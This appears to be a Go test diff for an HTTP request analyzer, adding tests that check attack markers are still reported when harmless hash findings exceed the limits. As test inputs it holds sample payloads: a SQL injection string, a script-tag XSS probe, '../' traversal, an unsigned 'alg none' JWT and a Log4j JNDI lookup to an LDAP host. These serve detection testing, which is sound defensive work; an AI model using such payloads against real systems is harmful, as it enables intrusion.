@@ -454,8 +454,65 @@ func TestFailureIsAFinding(t *testing.T) {
 	// of range; the analysis reports that and does not panic.
 	h := rawhttp.ParseHead([]byte("GET /a-much-longer-target-than-the-head HTTP/1.1\r\nX: y\r\n\r\n"))
 	r := Analyze(Input{Head: []byte("GET / HTTP/1.1\r\n\r\n"), Parsed: &h})
-	if got := codes(r); got != "analysis_failed" || r.Findings[0].In != InNone {
-		t.Errorf("findings %s", got)
+	if got := codes(r); got != "analysis_failed" || r.Findings[0].In != InNone || strings.Join(r.Codes, " ") != "analysis_failed" {
+		t.Errorf("findings %s, codes %v", got, r.Codes)
+	}
+}
+
+// A sender cannot hide the marker of an attack behind harmless findings:
+// the codes count every finding, and attack markers take the reported
+// places first.
+func TestAttacksSurviveTheLimits(t *testing.T) {
+	hex := "0123456789abcdef0123456789abcdef"
+	var fields []string
+	for range MaxFindings {
+		fields = append(fields, "X-H: "+hex)
+	}
+	r := analyze(req("/", fields...), "' OR 1=1 --")
+	if len(r.Findings) != MaxFindings || r.Dropped == 0 {
+		t.Fatalf("%d findings, %d dropped", len(r.Findings), r.Dropped)
+	}
+	if len(of(r, CodeSQLInjection)) == 0 {
+		t.Errorf("the attack marker lost its place to hashes: %v", r.Codes)
+	}
+	if strings.Join(r.Codes, " ") != "hash sql_injection" {
+		t.Errorf("codes %v", r.Codes)
+	}
+	// The order stays by part and offset.
+	if last := r.Findings[len(r.Findings)-1]; last.Code != CodeSQLInjection || last.In != InBody {
+		t.Errorf("last finding %+v", last)
+	}
+
+	// Beyond the findings held while collecting, an attack marker is still
+	// collected, because markers are searched before tokens.
+	body := strings.Repeat(hex+" ", maxCollected+10) + "<script>alert(1)</script>"
+	r = analyze(req("/"), body)
+	if len(of(r, CodeXSS)) == 0 || !strings.Contains(strings.Join(r.Codes, " "), "xss") {
+		t.Errorf("xss after %d hashes: codes %v, %d dropped", maxCollected, r.Codes, r.Dropped)
+	}
+
+	// More markers than are collected: the codes still name the marker
+	// that comes after them.
+	r = analyze(req("/"), strings.Repeat("../", maxCollected+10)+"<script>alert(1)</script>")
+	if !strings.Contains(strings.Join(r.Codes, " "), "xss") || len(of(r, CodeXSS)) != 0 {
+		t.Errorf("xss after %d markers: codes %v, reported %d", maxCollected, r.Codes, len(of(r, CodeXSS)))
+	}
+
+	// An unsigned token is a code of its own in the codes.
+	unsigned := base64.RawURLEncoding.EncodeToString([]byte(`{"alg":"none"}`)) + "." +
+		base64.RawURLEncoding.EncodeToString([]byte(`{"sub":"1234567890"}`)) + "."
+	r = analyze(req("/", "Authorization: Bearer "+unsigned), "")
+	if !strings.Contains(strings.Join(r.Codes, " "), CodeJWTAlgNone) {
+		t.Errorf("codes of an unsigned token: %v", r.Codes)
+	}
+}
+
+// A Log4j lookup that the raw bytes show already keeps the template marker
+// away from the decoded form of its value too.
+func TestLookupInEncodedValue(t *testing.T) {
+	r := analyze(req("/?x=${jndi:ldap://a%2eb/c}"), "")
+	if len(of(r, CodeLog4Shell)) == 0 || len(of(r, CodeTemplate)) != 0 {
+		t.Errorf("findings %s", codes(r))
 	}
 }
 
